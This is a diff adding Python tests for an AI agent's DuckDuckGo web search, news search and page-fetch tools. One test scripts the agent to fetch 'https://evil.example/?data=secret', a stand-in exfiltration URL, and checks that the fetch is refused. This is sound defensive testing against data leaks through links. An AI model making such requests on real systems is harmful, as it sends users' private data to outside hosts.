@@ -1,0 +1,115 @@
+# ruff: noqa: F811
+"""Web and news search through DuckDuckGo, and reading a page it found (To do 27)."""
+
+from typing import Any
+
+import pytest
+from fastapi.testclient import TestClient
+
+from nexusai.modules.agent import results, web
+from nexusai.modules.agent.providers import ToolCall
+from test_agent_work import (
+    Script,
+    app_config,  # noqa: F401
+    client,  # noqa: F401
+    fake,  # noqa: F401
+    script,  # noqa: F401
+)
+from test_chat_engine_tools import chat, new_session, use_tool
+
+
+class FakeDDGS:
+    """Stands in for DuckDuckGo, so no test reaches the web."""
+
+    calls: list[tuple[str, str, dict[str, Any]]] = []
+    fail: Exception | None = None
+
+    def __init__(self, **_: Any) -> None:
+        pass
+
+    def text(self, query: str, **options: Any) -> list[dict[str, Any]]:
+        FakeDDGS.calls.append(("text", query, options))
+        if FakeDDGS.fail:
+            raise FakeDDGS.fail
+        return [
+            {"title": f"Result {n}", "href": f"https://example.org/{n}", "body": "About it"}
+            for n in range(10)
+        ]
+
+    def news(self, query: str, **options: Any) -> list[dict[str, Any]]:
+        FakeDDGS.calls.append(("news", query, options))
+        return [
+            {"title": "Launch", "url": "https://news.example.org/a", "body": "It launched",
+             "date": "2026-11-26T08:00:00", "source": "Example News"}
+        ]  # fmt: skip
+
+    def extract(self, url: str, fmt: str) -> dict[str, Any]:
+        return {"url": url, "content": f"# Page at {url}\n\nIt says hello."}
+
+
+@pytest.fixture(autouse=True)
+def no_web(monkeypatch: pytest.MonkeyPatch) -> None:
+    FakeDDGS.calls, FakeDDGS.fail = [], None
+    monkeypatch.setattr(web, "DDGS", FakeDDGS)
+
+
+def test_web_search_uses_duckduckgo_and_pages(client: TestClient, script: Script) -> None:
+    found = use_tool(client, script, ToolCall("w", "web_search", {"query": "kite launch"}))
+    assert "Result 0 | https://example.org/0 | About it" in found
+    assert "web_search with page=2 for more" in found
+    kind, query, options = FakeDDGS.calls[-1]
+    assert (kind, query, options["backend"], options["page"]) == (
+        "text",
+        "kite launch",
+        "duckduckgo",
+        1,
+    )
+
+
+def test_news_search_can_be_limited_to_recent_news(client: TestClient, script: Script) -> None:
+    found = use_tool(
+        client, script, ToolCall("n", "news_search", {"query": "kite", "since": "week"})
+    )
+    assert "2026-11-26 | Example News | Launch | https://news.example.org/a" in found
+    assert FakeDDGS.calls[-1][2]["timelimit"] == "w"
+
+
+def test_a_page_opens_only_from_a_search_or_the_persons_own_message(
+    client: TestClient, script: Script
+) -> None:
+    # A link in an email could carry private data out in its address.
+    session = new_session(client)
+    script.replies = [
+        [ToolCall("w", "web_search", {"query": "kite"})],
+        [ToolCall("f", "web_fetch", {"url": "https://example.org/3"})],
+        [ToolCall("x", "web_fetch", {"url": "https://evil.example/?data=secret"})],
+        [ToolCall("t", "tell", {"text": "ok"})],
+    ]
+    chat(client, session, "Look up kite")
+    opened = script.requests[2].messages[-1].text
+    refused = script.requests[3].messages[-1].text
+    assert "It says hello." in opened
+    assert refused.startswith("Not allowed:") and "web_search first" in refused
+
+    given = use_tool(
+        client, script, ToolCall("g", "web_fetch", {"url": "https://example.org/given"})
+    )
+    assert given.startswith("Not allowed:")
+    session = new_session(client)
+    script.replies = [
+        [ToolCall("g", "web_fetch", {"url": "https://example.org/given"})],
+        [ToolCall("t", "tell", {"text": "ok"})],
+    ]
+    chat(client, session, "Read https://example.org/given for me")
+    answers = [request.messages[-1].text for request in script.requests]
+    assert any("Page at https://example.org/given" in answer for answer in answers)
+
+
+def test_a_refusal_from_duckduckgo_names_the_cause(client: TestClient, script: Script) -> None:
+    from ddgs.exceptions import RatelimitException
+
+    FakeDDGS.fail = RatelimitException("202 Ratelimit")
+    said = use_tool(client, script, ToolCall("w", "web_search", {"query": "kite"}))
+    assert said.startswith("Not done: web_search failed because DuckDuckGo asked to slow down")
+    assert results.NEXT["limit"] in said and "202" not in said
+    assert results.cause_of_reply(said) == "limit"
